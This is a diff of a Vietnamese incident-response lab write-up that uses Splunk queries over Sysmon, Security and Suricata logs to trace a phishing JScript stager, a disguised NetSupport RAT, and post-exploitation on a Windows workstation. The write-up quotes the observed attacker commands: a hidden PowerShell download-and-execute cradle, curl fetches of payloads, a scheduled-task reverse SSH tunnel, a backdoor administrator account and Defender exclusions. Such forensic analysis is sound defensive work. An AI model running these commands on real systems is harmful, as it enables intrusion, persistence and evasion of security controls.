@@ -8,9 +8,9 @@ A leading tech firm, TechSynergy, has detected an anomaly after an employee enga
 
 ### Danh sách host
 
-| Host | IP |
-|---|---|
-| DC01 | `10.10.11.216` |
+| Host    | IP             |
+| ------- | -------------- |
+| DC01    | `10.10.11.216` |
 | IT-WS01 | `10.10.11.130` |
 
 **Domain:** `corp.local`
@@ -23,7 +23,7 @@ Lab cung cấp Windows Event Logs và Suricata logs trên Splunk.
 
 ### 1. Initial Access — Phishing Attachment
 
-Dựa trên mô tả tình huống, một nhân viên đã tương tác với tệp đính kèm email, sau đó hoạt động bất thường xuất hiện trong hệ thống. Ta có giả thuyết ban đầu đó là tệp đính kèm được tải qua trình duyệt web, sau khi tải về, trình duyệt sẽ gắn kèm **Mark-of-the-Web (MOTW)** dưới dạng Alternate Data Stream (ADS) chứa thông tin về nguồn gốc tệp tải về. Sự kiện này được ghi nhận bởi **Sysmon Event ID 15**:
+Dựa trên mô tả tình huống, một nhân viên đã tương tác với tệp đính kèm email, sau đó hoạt động bất thường xuất hiện trong hệ thống. Ta có giả thuyết ban đầu đó là tệp đính kèm được tải qua trình duyệt web, sau khi tải về, trình duyệt sẽ gắn kèm **Mark-of-the-Web (MOTW)** dưới dạng 1 Alternate Data Stream (ADS) với tên Zone.Identifier chứa thông tin về nguồn gốc tệp tải về. Sự kiện này được ghi nhận bởi **Sysmon Event ID 15**:
 
 ```spl
 index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
@@ -68,7 +68,7 @@ index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
 
 ![](images/image3.png)
 
-Vào khoảng **2025-07-17 19:39:23**, `wscript.exe` được khởi chạy để thực thi tệp `Invoice_2326.js` (**WScript** hay Windows Script Host là thành phần có sẵn trong Windows, có chức năng thực thi script VBScript hoặc JScript). Ngay sau đó, ghi nhận chuỗi hoạt động bất thường sau:
+Vào khoảng **2025-07-17 19:39:23**, cmd.exe khởi chạy wscript.exe` để thực thi script `Invoice_2326.js` (**WScript** hay Windows Script Host là thành phần có sẵn trong Windows, có chức năng thực thi script VBScript hoặc JScript). Ngay sau đó, ghi nhận chuỗi hoạt động bất thường sau:
 
 - Một câu lệnh PowerShell được thực thi và tải và thực thi script `update.ps1` từ cùng server
 - Binary lạ `netsupport.exe` xuất hiện trong thư mục có tên ngẫu nhiên dưới thư mục cha là `AppData\Roaming`
@@ -91,7 +91,7 @@ index=main source="XmlWinEventLog:Security" host="IT-WS01"
 Trong log được cung cấp, không ghi nhận record nào liên quan đến phiên đăng nhập của user `danderson` 
 
 ### 3. Process tree
-```sql
+```spl
 index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational" host="IT-WS01" EventCode=1 earliest="07/17/2025:19:37:00"
 | table _time host user IntegrityLevel LogonId parent_process_id parent_process_path process_id CommandLine
 | sort _time
@@ -189,9 +189,9 @@ index=main source=XmlWinEventLog:Security host="IT-WS01" earliest="07/17/2025:19
 
 ```
 
-### 4. Process `wscript.exe` — JScript Loader
+### 4. Process `wscript.exe` — JScript Stager
 
-Ghi nhận 2 instance wscript.exe chạy Invoice_2326.js: **PID:** 12380, 13924 — **Thời điểm khởi chạy:** 2025-07-17 19:39:23, 19:40:39
+Ghi nhận 2 instance wscript.exe chạy script Invoice_2326.js: **PID:** 12380, 13924 — **Thời điểm khởi chạy cách nhau khoảng 1 phút:** 2025-07-17 19:39:23, 19:40:39
 
 ```spl
 index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
@@ -205,8 +205,7 @@ index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
 ![](images/image5.png)
 
 ![](images/image6.png)
-
-Mỗi instance `wscript.exe` khởi chạy một lệnh PowerShell:
+2 instance wscript.exe khởi chạy cùng một lệnh PowerShell:
 
 ```
 powershell.exe -NoProfile -WindowStyle Hidden -Command "IEX ((New-Object System.Net.WebClient).DownloadString('http://10.10.5.142/update.ps1'))"
@@ -216,7 +215,34 @@ Lệnh này tải script `update.ps1` từ `http://10.10.5.142/update.ps1` rồi
 - `-NoProfile`: Bỏ qua việc nạp PowerShell profile
 - `-WindowStyle Hidden`: Ẩn cửa sổ PowerShell thực thi
 
-### 5. Process `powershell.exe` — Dropper/Loader
+```spl
+index=main source=XmlWinEventLog:Security host="IT-WS01"   earliest="07/17/2025:19:37:00" latest="07/17/2025:19:50:00" EventCode=4688 new_process_id IN (0x305c, 0x3664)
+| table _time SubjectUserName SubjectLogonId MandatoryLabel TokenElevationType parent_process_id parent_process_path new_process_id new_process
+| sort _time EventRecordID
+```
+
+![](images/image37.png)
+
+```spl
+index=main source=XmlWinEventLog:Security host="IT-WS01" latest="07/17/2025:19:50:00" EventCode=4688 new_process_id=0x2bf4
+| table _time SubjectUserName SubjectLogonId MandatoryLabel TokenElevationType parent_process_id parent_process_path new_process_id new_process
+| sort _time EventRecordID
+```
+
+![](images/image38.png)
+
+```spl
+index=main source=XmlWinEventLog:Security host="IT-WS01" earliest="07/17/2025:19:39:00" latest="07/17/2025:19:41:00" EventCode=4688
+| eval parent_process_id=tonumber(parent_process_id, 16), new_process_id=tonumber(new_process_id, 16)
+| table _time SubjectUserName SubjectLogonId MandatoryLabel parent_process_id parent_process_path new_process_id new_process
+| sort _time EventRecordID
+```
+
+![](images/image39.png)
+
+Security Event ID 4688 xác nhận cả hai instance wscript.exe đều được khởi chạy bởi process cmd.exe (PID 11252), với Integrity Level = High và TokenElevationType = \%\%1937 (Elevated Token). Cả hai instance wscript.exe đã kế thừa elevated access token từ process cha, khiến các process con tiếp theo, bao gồm powershell.exe và netsupport.exe, cũng được thực thi với đặc quyền cao. Tuy nhiên, cả Security Event ID 4688 và Sysmon Event ID 1 đều không ghi nhận sự kiện khởi tạo của instance cmd.exe này. Bên cạnh đó, nếu user danderson trực tiếp nhấp đúp vào tệp JScript, chuỗi thực thi thông thường sẽ là explorer.exe → wscript.exe, thay vì cmd.exe → wscript.exe. Do đó, hiện chưa đủ bằng chứng để xác định cách thức tệp JScript được thực thi cũng như cơ chế mà process cmd.exe có được elevated access token.
+
+### 5. Process `powershell.exe`
 
 2 instance powershell tương ứng với 2 lần wscript chạy: **PID:** 10192, 4876 — **Thời điểm khởi chạy:** 2025-07-17 19:39:23, 19:40:39
 
@@ -242,7 +268,7 @@ Thống kê Sysmon event id liên quan đến hai process này:
 
 ![](images/image8.png)
 
-Cả hai process đều kết thúc chỉ vài giây sau khi khởi chạy. Hành vi ghi nhận được sau đó từ chúng bao gồm: drop payload, thiết lập persistence qua Run Key rồi kết thúc ngay cho thấy script update.ps1 đóng vai trò một **loader giai đoạn đầu**, có nhiệm vụ duy nhất là triển khai và khởi chạy payload chính.
+Cả hai process đều kết thúc chỉ vài giây sau khi khởi chạy. Hành vi ghi nhận được sau đó từ chúng bao gồm: drop payload, thiết lập persistence qua Run Key rồi kết thúc ngay cho thấy script update.ps1 đóng vai trò một **dropper giai đoạn đầu**, có nhiệm vụ duy nhất là triển khai và khởi chạy payload chính.
 
 #### 5.1. Kết nối mạng
 
@@ -259,7 +285,7 @@ index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
 
 Vào **2025-07-17 19:39:29**, process `powershell.exe` (PID 10192) kết nối tới `10.10.5.142:80` — đây là kết nối tải script `update.ps1`.
 
-#### 5.2. File Creation — Payload drop
+#### 5.2. File Creation — Drop netsupport.exe
 
 ```spl
 index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
@@ -274,14 +300,14 @@ index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
 
 Cả hai process đều tạo thư mục có tên ngẫu nhiên trong `AppData\Roaming` rồi drop binary `netsupport.exe` vào đó:
 
-| Thời gian | PID | Đường dẫn |
-|---|---|---|
+| Thời gian           | PID   | Đường dẫn                                                    |
+| ------------------- | ----- | ------------------------------------------------------------ |
 | 2025-07-17 19:39:29 | 10192 | `C:\Users\danderson\AppData\Roaming\P8jTg6Hj\netsupport.exe` |
-| 2025-07-17 19:40:40 | 4876 | `C:\Users\danderson\AppData\Roaming\hkcJM8qC\netsupport.exe` |
+| 2025-07-17 19:40:40 | 4876  | `C:\Users\danderson\AppData\Roaming\hkcJM8qC\netsupport.exe` |
 
 Payload được đặt tên `netsupport.exe`, có thể nhằm giả mạo phần mềm quản trị từ xa hợp lệ **NetSupport Manager** vốn được thiết kế cho IT Support.
 
-#### 5.3. File hash
+#### 5.3. File hash - netsupport.exe
 
 ```spl
 index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
@@ -349,7 +375,7 @@ index=main host="IT-WS01" earliest="07/17/2025:19:40:00"
 
 Chưa ghi nhận Run Key kích hoạt và khởi chạy `netsupport.exe` thêm lần nào.
 
-### 6. Process `netsupport.exe` (PID 12792) — RAT chính
+### 6. Process `netsupport.exe` (PID 12792) — RAT
 
 **Thời điểm khởi chạy:** 2025-07-17 19:40:41
 
@@ -385,7 +411,7 @@ index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
 
 ![](images/image18.png)
 
-Process `netsupport.exe` kết thúc vào **2025-07-18 08:43:56** — tổng cộng khoảng **13 tiếng** hoạt động liên tục. Thời gian hoạt động kéo dài kết hợp với các kết nối mạng liên tục xác nhận đây là một malware thuộc loại **RAT (Remote Access Trojan)**, duy trì kết nối và nhận lệnh từ C2.
+Process `netsupport.exe` kết thúc vào **2025-07-18 08:43:56** — tổng cộng khoảng **13 tiếng** hoạt động liên tục. Trong khoảng thời gian này RAT duy trì kết nối và thực thi lệnh từ C2.
 
 #### 6.2. Kết nối C2
 
@@ -413,12 +439,19 @@ index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
 
 Process `netsupport.exe` liên tục duy trì kết nối tới C2 `10.10.5.100:9001`. Ngoài ra, vào **2025-07-17 19:41:43**, ghi nhận kết nối tới DC01 (`10.10.11.216`) qua port 135 (RPC Endpoint Mapper) để hỏi port động, sau đó kết nối tới port 49667 để gọi hàm RPC từ xa.
 
+```spl
+host="eve.json" event_type=dcerpc src_ip=10.10.11.130 dest_ip=10.10.11.216 dest_port IN (135,49667)
+| table _time flow_id src_port dest_port dcerpc.request dcerpc.interfaces{}.uuid dcerpc.req.opnum dcerpc.response dcerpc.call_id
+| sort _time
+```
+
+![[images/image46.png]]
+
+Log suricata cho biết RAT gọi các hàm thuộc DRSUAPI interface (uuid = e3514235-4b06-11d1-ab04-00c04fc2dcd2), trong đó chỉ có 1 hàm đáng chú ý đó là IDL_DRSCrackNames (opnum 12) - hàm này có chức năng truy vấn AD object và chuyển tên object thành định dạng được hỗ trợ (Distinguished Name, SID, ...) . Có thể các kết nối này nhằm mục đính Discovery.
 #### 6.3. Các lệnh thực thi từ C2
 
 ```spl
-index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
-  host="IT-WS01" earliest="07/17/2025:19:40:00"
-  parent_process_id=12792 {c73af8d8-51b9-6879-6914-000000005300} EventCode=1
+index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational" host="IT-WS01" earliest="07/17/2025:19:40:00" parent_process_id=12792 {c73af8d8-51b9-6879-6914-000000005300} EventCode=1
 | table _time host user IntegrityLevel LogonId parent_process_id
   parent_process_path process_id CommandLine
 | sort _time EventRecordID
@@ -430,36 +463,34 @@ Tất cả các lệnh sau đều được thực thi dưới danh tính `dander
 
 ##### 6.3.1. Discovery (19:44 – 20:08)
 
-| Thời gian | Lệnh | Mô tả |
-|---|---|---|
-| 19:44:03 | `net user /domain` | Liệt kê toàn bộ user trong domain `corp.local` |
-| 19:44:04 | `net user` | Liệt kê user cục bộ |
-| 19:45:18 | `whoami /all` | Kiểm tra username, SID, group và privilege của user hiện tại (`danderson`) |
-| 19:46:23 | `net group "Domain Admins" /domain` | Liệt kê thành viên thuộc nhóm Domain Admins |
-| 19:49:12 | `net group "Domain Admins" /domain` | Thực hiện lại lệnh trên |
-| 19:50:23 | `net user ServiceAdmin /domain` | Truy vấn thông tin tài khoản domain `ServiceAdmin` |
-| 19:52:49 | `net user ServiceAdmin /domain` | Thực hiện lại lệnh trên |
-| 19:53:59 | `cmdkey /add:DC01 /user:CORP\ServiceAdmin /pass:FakePass123!` | Lưu credentials của user `ServiceAdmin` vào Windows Credential Manager để windows tự động xác thực mà không yêu cầu nhập password bằng tay |
-| 19:55:10 | `cmdkey /list` | Xác nhận credentials đã được lưu thành công |
-| 19:56:11 | `net view \\CORP.local\SYSVOL` | Liệt kê các items trong share SYSVOL (thường chứa GPP Passwords, GPO và logon script) |
-| 19:57:19 | `tasklist \| find ssh` | Kiểm tra xem SSH daemon có đang chạy không |
-| 19:58:45 | `ping -n 1 DC01` | Kiểm tra kết nối tới DC |
-| 20:01:19 | `net view \\CORP.local` | Liệt kê các share trên DC |
-| 20:02:24 | `net view \\CORP.local\SYSVOL` | Liệt kê lại items trong SYSVOL |
-| 20:03:40 | `tasklist` | Liệt kê process đang chạy |
-| 20:08:17 | `whoami /all` | Kiểm tra lại thông tin chi tiết user `danderson` |
+| Thời gian | Lệnh                                                          | Mô tả                                                                                                                                               |
+| --------- | ------------------------------------------------------------- | --------------------------------------------------------------------------------------------------------------------------------------------------- |
+| 19:44:03  | `net user /domain`                                            | Liệt kê toàn bộ user trong domain `corp.local`                                                                                                      |
+| 19:44:04  | `net user`                                                    | Liệt kê user cục bộ                                                                                                                                 |
+| 19:45:18  | `whoami /all`                                                 | Kiểm tra username, SID, group và privilege của user hiện tại (`danderson`)                                                                          |
+| 19:46:23  | `net group "Domain Admins" /domain`                           | Liệt kê thành viên thuộc nhóm Domain Admins                                                                                                         |
+| 19:49:12  | `net group "Domain Admins" /domain`                           | Thực hiện lại lệnh trên                                                                                                                             |
+| 19:50:23  | `net user ServiceAdmin /domain`                               | Truy vấn thông tin tài khoản domain `ServiceAdmin`                                                                                                  |
+| 19:52:49  | `net user ServiceAdmin /domain`                               | Thực hiện lại lệnh trên                                                                                                                             |
+| 19:53:59  | `cmdkey /add:DC01 /user:CORP\ServiceAdmin /pass:FakePass123!` | Lưu credentials của user `ServiceAdmin` vào Windows Credential Manager để windows tự động xác thực với DC01 mà không yêu cầu nhập password bằng tay |
+| 19:55:10  | `cmdkey /list`                                                | Xác nhận credentials đã được lưu thành công                                                                                                         |
+| 19:56:11  | `net view \\CORP.local\SYSVOL`                                | Liệt kê các items trong share SYSVOL (thường chứa GPP Passwords, GPO và logon script)                                                               |
+| 19:57:19  | `tasklist \| find ssh`                                        | Kiểm tra xem SSH daemon có đang chạy không                                                                                                          |
+| 19:58:45  | `ping -n 1 DC01`                                              | Kiểm tra kết nối tới DC                                                                                                                             |
+| 20:01:19  | `net view \\CORP.local`                                       | Liệt kê các share trên DC                                                                                                                           |
+| 20:02:24  | `net view \\CORP.local\SYSVOL`                                | Liệt kê lại items trong SYSVOL                                                                                                                      |
+| 20:03:40  | `tasklist`                                                    | Liệt kê process đang chạy                                                                                                                           |
+| 20:08:17  | `whoami /all`                                                 | Kiểm tra lại thông tin chi tiết user `danderson`                                                                                                    |
 
 ##### 6.3.2. Tải và thực thi `install.bat` (20:17 – 20:29)
 
-| Thời gian | Lệnh | Mô tả |
-|---|---|---|
-| 20:17:03 | `cmd /c "wget http://10.10.5.142/install.bat -O ..."` | Thử tải `install.bat` bằng `wget`, nhưng `wget` không có sẵn trong cmd nên lệnh thất bại |
-| 20:26:41 | `curl http://10.10.5.142/install.bat -o C:/Users/danderson/install.bat` | 9 phút sau, chuyển sang `curl` để tải `install.bat` |
-| 20:29:07 | `cmd.exe /c C:/Users/danderson/install.bat` | Thực thi batch script |
+| Thời gian | Lệnh                                                                                 | Mô tả                                                                                    |
+| --------- | ------------------------------------------------------------------------------------ | ---------------------------------------------------------------------------------------- |
+| 20:17:03  | `cmd /c "wget http://10.10.5.142/install.bat -O C:/Users/\x16danderson/install.bat"` | Thử tải `install.bat` bằng `wget`, nhưng `wget` không có sẵn trong cmd nên lệnh thất bại |
+| 20:26:41  | `curl http://10.10.5.142/install.bat -o C:/Users/danderson/install.bat`              | 9 phút sau, chuyển sang `curl` để tải `install.bat`                                      |
+| 20:29:07  | `cmd.exe /c C:/Users/danderson/install.bat`                                          | Thực thi batch script                                                                    |
 
----
-
-### 7. Thực thi `install.bat` — SSH Tunnel Setup
+### 7. Thực thi `install.bat` — Reverse SSH Tunnel 
 
 **PID cmd.exe:** 9844
 
@@ -473,8 +504,17 @@ index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
 ![](images/image22.png)
 
 Script `install.bat` drop binary SSH client (`ssh.exe`) và SSH server (`sshd.exe`) vào thư mục `C:\ProgramData\sshd\`. Có thể lệnh `tasklist | find ssh` trước đó không cho thấy thấy SSH server đang chạy, nên attacker quyết định tự triển khai.
+#### 7.1. Tạo cặp khóa cho ssh client
+```spl
+index=main host="IT-WS01" earliest="07/17/2025:20:25:00" latest="07/17/2025:20:40:00" EventCode=4688 parent_process_id=0x2674
+| eval parent_process_id=tonumber(parent_process_id, 16), new_process_id=tonumber(new_process_id, 16)
+| table _time SubjectUserName SubjectLogonId MandatoryLabel parent_process_id parent_process_path new_process_id new_process
+| sort _time EventRecordID
+```
 
-#### 7.1. Scheduled Task — Reverse SSH Tunnel
+![](images/image40.png)
+Vào 2025-07-17 20:29:08, trước khi thiết lập reverse ssh tunnel, attacker khởi chạy C:\Windows\System32\OpenSSH\ssh-keygen.exe tạo 1 cặp khóa public và private key dùng cho quá trình xác thực với Ssh server của attacker về sau.
+#### 7.2. Scheduled Task — Reverse SSH Tunnel
 
 ```spl
 index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
@@ -492,12 +532,12 @@ schtasks.exe /create /sc minute /mo 1 /tn "SSH Key Exchange" /rl highest
   -o StrictHostKeyChecking=no -o ServerAliveInterval=60 -o ServerAliveCountMax=15"
 ```
 
-Attacker tạo schedule task thiết lập một **reverse SSH tunnel** trên máy victim với luồng hoạt động như sau:
+Vào 2025-07-17 20:29:13, attacker tạo schedule task thiết lập một **reverse SSH tunnel** trên máy victim với luồng hoạt động như sau:
 
-1. SSH client trên máy victim chủ động kết nối outbound tới SSH server trên `10.10.5.142:22` (port SSH mặc định)
+1. SSH client trên máy victim chủ động kết nối outbound tới SSH server trên `10.10.5.142:22` (port SSH mặc định) thiết lập 1 SSH tunnel truyền dữ liệu được encrypt
 2. Attacker kết nối SSH tới `10.10.5.142` trên port 369 (ví dụ: `ssh -p 369 root@127.0.0.1`)
-3. Mọi lệnh attacker gửi vào `10.10.5.142:369` được chuyển tiếp qua SSH tunnel
-4. SSH client trên máy victim nhận lệnh, kết nối TCP tới `127.0.0.1:2222` (local SSH server `sshd`) để gửi lệnh
+3. Mọi lệnh/dữ liệu attacker gửi vào `10.10.5.142:369` được chuyển tiếp qua SSH tunnel
+4. SSH client trên máy victim nhận lệnh/dữ liệu, kết nối TCP tới `127.0.0.1:2222` , chuyển tiếp lệnh/dữ liệu tới process đang listen trên port 2222 (quá trình điều tra sau đó cho biết process ở đây là sshd)
 5. `sshd:2222` thực thi lệnh rồi trả kết quả ngược lại qua tunnel đã thiết lập
 
 Task chạy **mỗi 1 phút** với quyền hạn cao nhất (`/rl highest`) nhằm duy trì tunnel, và được đặt tên `SSH Key Exchange` để giả mạo task quản trị vô hại.
@@ -510,9 +550,9 @@ Task chạy **mỗi 1 phút** với quyền hạn cao nhất (`/rl highest`) nh�
 | `-o ServerAliveInterval=60` | Gửi gói keepalive mỗi 60 giây để duy trì tunnel |
 | `-o ServerAliveCountMax=15` | Cho phép 15 gói keepalive liên tiếp không được trả lời trước khi ngắt kết nối |
 
-**`StrictHostKeyChecking`:** Khi SSH vào server lần đầu, client nhận host key và đối chiếu thông tin đã lưu trong tệp `~/.ssh/known_hosts`. Với giá trị `no`, SSH vẫn kết nối ngay cả khi host key bị thay đổi — giúp attacker thiết lập kết nối tự động mà không cần xác nhận bằng tay.
+**`StrictHostKeyChecking`:** Khi SSH vào server lần đầu, client nhận host key và đối chiếu thông tin đã lưu trong tệp `~/.ssh/known_hosts`. Với giá trị `no`, SSH vẫn kết nối ngay cả khi host key bị thay đổi — giúp attacker thiết lập kết nối tự động khi host key thay đổi mà không cần xác nhận bằng tay.
 
-#### 7.2. Scheduled Task — SSH Server
+#### 7.3. Scheduled Task — SSH Server
 
 ```
 schtasks.exe /create /sc minute /mo 1 /tn "SSH Server" /rl highest
@@ -521,7 +561,7 @@ schtasks.exe /create /sc minute /mo 1 /tn "SSH Server" /rl highest
 
 Tạo task tự động khởi chạy SSH server trên máy victim để nhận lệnh được chuyển tiếp qua tunnel.
 
-#### 7.3. Xác nhận task đã đăng ký
+#### 7.5. Xác nhận task đã đăng ký
 
 ```spl
 index=main host="IT-WS01" earliest="07/17/2025:20:29:10"
@@ -544,36 +584,52 @@ index=main source=XmlWinEventLog:Microsoft-Windows-TaskScheduler/Operational
 
 Event 100 (Task Started) ghi nhận cả hai task được khởi chạy lần đầu vào **2025-07-17 20:30:01**.
 
-#### 7.4. Thiết lập ACL cho SSH key
+#### 7.6. Thiết lập ACL cho SSH key
 
-| Thời gian | Lệnh | Mô tả |
-|---|---|---|
-| 20:29:13 | `icacls "C:\ProgramData\sshd\config\keys\id_rsa" /grant:r "danderson:(R)"` | Thay thế mọi quyền đã cấp tường minh bằng quyền **Read** cho user `danderson` |
-| 20:29:13 | `icacls "C:\ProgramData\sshd\config\keys\id_rsa" /inheritance:r` | Vô hiệu hóa kế thừa quyền và xóa toàn bộ quyền kế thừa từ thư mục cha |
+| Thời gian | Lệnh                                                                       | Mô tả                                                                         |
+| --------- | -------------------------------------------------------------------------- | ----------------------------------------------------------------------------- |
+| 20:29:13  | `icacls "C:\ProgramData\sshd\config\keys\id_rsa" /grant:r "danderson:(R)"` | Thay thế mọi quyền đã cấp tường minh bằng quyền **Read** cho user `danderson` |
+| 20:29:13  | `icacls "C:\ProgramData\sshd\config\keys\id_rsa" /inheritance:r`           | Vô hiệu hóa kế thừa quyền và xóa toàn bộ quyền kế thừa từ thư mục cha         |
+#### 7.7. Xác nhận attacker gửi lệnh qua ssh
+```spl
+index=main host="IT-WS01" earliest="07/17/2025:20:30:00" EventCode=1 parent_process_path=*sshd.exe
+| table _time host user IntegrityLevel LogonId parent_process_id parent_process_path process_id CommandLine
+| sort _time
+```
 
-### 8. Tiếp tục hoạt động post-Exploitation trên IT-WS01
+![](images/image42.png)
+
+```spl
+index=main host="IT-WS01" earliest="07/17/2025:20:25:00" EventCode=4688 parent_process_path=*sshd.exe
+| eval parent_process_id=tonumber(parent_process_id, 16), new_process_id=tonumber(new_process_id, 16)
+| stats count by new_process
+```
+![](images/image43.png)
+Sysmon Event ID 1 và Security Event 4688 đều chưa ghi nhận sshd.exe khởi chạy các command shell như cmd.exe hoặc powershell.exe để thực thi lệnh.
+
+### 8. Tiếp tục hoạt động post-exploitation trên IT-WS01
 
 Sau khi thiết lập SSH tunnel, attacker tiếp tục thực thi các lệnh qua `netsupport.exe`:
 
 #### 8.1. Kiểm tra SSH Server và tạo tài khoản backdoor
 
-| Thời gian | Lệnh | Mô tả |
-|---|---|---|
-| 20:44:30 | `netstat -ano \| findstr 2222` | Kiểm tra SSH server đã lắng nghe trên port 2222 chưa |
-| 20:50:07 | `net localgroup "Remote Desktop Users" WDAGUtilityAccount2 /add` | Thêm user `WDAGUtilityAccount2` vào nhóm RDP (lệnh này thất bại do user chưa tồn tại) |
-| 20:51:35 | `net localgroup administrators` | Liệt kê thành viên nhóm Administrators cục bộ |
-| 20:52:57 | `net localgroup Administrators WDAGUtilityAccount2 /add` | Thử thêm user WDAGUtilityAccount2 vào nhóm Administrators (lệnh này thất bại do user chưa tồn tại) |
+| Thời gian | Lệnh                                                             | Mô tả                                                                                              |
+| --------- | ---------------------------------------------------------------- | -------------------------------------------------------------------------------------------------- |
+| 20:44:30  | `netstat -ano \| findstr 2222`                                   | Kiểm tra SSH server đã lắng nghe trên port 2222 chưa                                               |
+| 20:50:07  | `net localgroup "Remote Desktop Users" WDAGUtilityAccount2 /add` | Thêm user `WDAGUtilityAccount2` vào nhóm RDP (lệnh này thất bại do user chưa tồn tại)              |
+| 20:51:35  | `net localgroup administrators`                                  | Liệt kê thành viên nhóm Administrators cục bộ                                                      |
+| 20:52:57  | `net localgroup Administrators WDAGUtilityAccount2 /add`         | Thử thêm user WDAGUtilityAccount2 vào nhóm Administrators (lệnh này thất bại do user chưa tồn tại) |
 
 **`WDAGUtilityAccount`** là tài khoản hệ thống (built-in) được Windows Defender Application Guard (WDAG) hoặc Windows Sandbox sử dụng. Tài khoản này thường ở trạng thái disabled và không thể dùng để đăng nhập. Attacker tạo tài khoản có tên gần giống (**thêm số 2** vào cuối) nhằm đánh lừa user khi quan sát qua GUI.
 
 #### 8.3. Tạo user và cấp quyền
 
-| Thời gian | Lệnh | Mô tả |
-|---|---|---|
-| 21:08:21 | `whoami /all` | Kiểm tra thông tin chi tiết user hiện tại |
-| 21:09:38 | `net user WDAGUtilityAccount2 Decryptme1488@ /add` | Tạo user cục bộ `WDAGUtilityAccount2` với password `Decryptme1488@` |
-| 21:11:02 | `net localgroup Administrators WDAGUtilityAccount2 /add` | Thêm vào nhóm Administrators |
-| 21:12:12 | `net localgroup "Remote Desktop Users" WDAGUtilityAccount2 /add` | Thêm vào nhóm Remote Desktop Users — cho phép user này RDP vào máy |
+| Thời gian | Lệnh                                                             | Mô tả                                                               |
+| --------- | ---------------------------------------------------------------- | ------------------------------------------------------------------- |
+| 21:08:21  | `whoami /all`                                                    | Kiểm tra thông tin chi tiết user hiện tại                           |
+| 21:09:38  | `net user WDAGUtilityAccount2 Decryptme1488@ /add`               | Tạo user cục bộ `WDAGUtilityAccount2` với password `Decryptme1488@` |
+| 21:11:02  | `net localgroup Administrators WDAGUtilityAccount2 /add`         | Thêm vào nhóm Administrators cục bộ                                 |
+| 21:12:12  | `net localgroup "Remote Desktop Users" WDAGUtilityAccount2 /add` | Thêm vào nhóm Remote Desktop Users — cho phép user này RDP vào máy  |
 
 ```spl
 index=main host="IT-WS01" earliest="07/17/2025:21:09:38"
@@ -599,16 +655,18 @@ Event 4732 xác nhận user `WDAGUtilityAccount2` đã được thêm vào cả 
 
 #### 8.4. Vô hiệu hóa Windows Defender
 
-| Thời gian | Lệnh | Mô tả |
-|---|---|---|
-| 21:12:12 | `powershell Get-MpThreat` | Truy xuất lịch sử mối đe dọa đã phát hiện — kiểm tra payload đã bị phát hiện chưa |
-| 21:13:22 | `powershell Get-MpPreference` | Kiểm tra cấu hình hiện tại của Window Defender |
-| 21:14:50 | `powershell "Add-MpPreference -ExclusionPath 'C:\Users\Public'"` | Loại trừ thư mục `C:\Users\Public` khỏi mục tiêu quét của Defender |
-| 21:23:51 | `curl http://10.10.5.142/mpms.exe -o C:/Users/danderson/Documents/mpms.exe` | Tải payload `mpms.exe`, đặt vào thư mục `C:/Users/danderson/Documents/`  |
-| 21:25:02 | `powershell "Add-MpPreference -ExclusionProcess ..."` | Loại trừ process `mpms.exe` khỏi phạm vi quét, defender sẽ không quét các tệp mà process này mở hoặc truy cập (đọc/ghi file, nạp DLL...), tuy nhiên, bản thân tệp thực thi này vẫn có thể bị quét |
-| 21:25:02 | `powershell Add-MpPreference -DisableBehaviorMonitoring True` | Cố tắt Behavior Monitoring (sai cmdlet) |
-| 21:25:02 | `powershell Add-MpPreference -DisDisableRealtimeMonitoring True` | Cố tắt Realtime Monitoring (sai tên tham số) |
-| 21:26:30 | *(Lặp lại 2 lệnh trên với dấu ngoặc kép)* | Thử lại — vẫn thất bại |
+| Thời gian | Lệnh                                                                        | Mô tả                                                                                                                                                                                             |
+| --------- | --------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| 21:12:12  | `powershell Get-MpThreat`                                                   | Truy xuất lịch sử mối đe dọa đã phát hiện — kiểm tra payload đã bị phát hiện chưa                                                                                                                 |
+| 21:13:22  | `powershell Get-MpPreference`                                               | Kiểm tra cấu hình hiện tại của Window Defender                                                                                                                                                    |
+| 21:14:50  | `powershell "Add-MpPreference -ExclusionPath 'C:\Users\Public'"`            | Loại trừ thư mục `C:\Users\Public` khỏi mục tiêu quét của Defender                                                                                                                                |
+| 21:23:51  | `curl http://10.10.5.142/mpms.exe -o C:/Users/danderson/Documents/mpms.exe` | Tải payload `mpms.exe`, đặt vào thư mục `C:/Users/danderson/Documents/`                                                                                                                           |
+| 21:25:02  | `powershell "Add-MpPreference -ExclusionProcess ..."`                       | Loại trừ process `mpms.exe` khỏi phạm vi quét, defender sẽ không quét các tệp mà process này mở hoặc truy cập (đọc/ghi file, nạp DLL...), tuy nhiên, bản thân tệp thực thi này vẫn có thể bị quét |
+| 21:25:02  | `powershell Add-MpPreference -DisableBehaviorMonitoring True`               | Cố tắt Behavior Monitoring (sai cmdlet)                                                                                                                                                           |
+| 21:25:02  | `powershell Add-MpPreference -DisDisableRealtimeMonitoring True`            | Cố tắt Realtime Monitoring (sai tên tham số và cmdlet)                                                                                                                                            |
+| 21:26:30  | `powershell "Add-MpPreference -DisableBehaviorMonitoring True"`             |                                                                                                                                                                                                   |
+| 21:26:30  | `powershell "Add-MpPreference -DisDisableRealtimeMonitoring True"`          |                                                                                                                                                                                                   |
+| 21:26:30  | `powershell "Add-MpPreference -DisableBehaviourMonitoring True"`            |                                                                                                                                                                                                   |
 
 Attacker đã sử dụng sai cmdlet: sử dụng `Add-MpPreference` thay vì `Set-MpPreference`, do đó, các lần cố tắt tính năng Behavior Monitoring và Realtime Monitoring của Window Defender đều **thất bại**. Tuy nhiên, việc thêm exclusion path và exclusion process đã **thành công**.
 
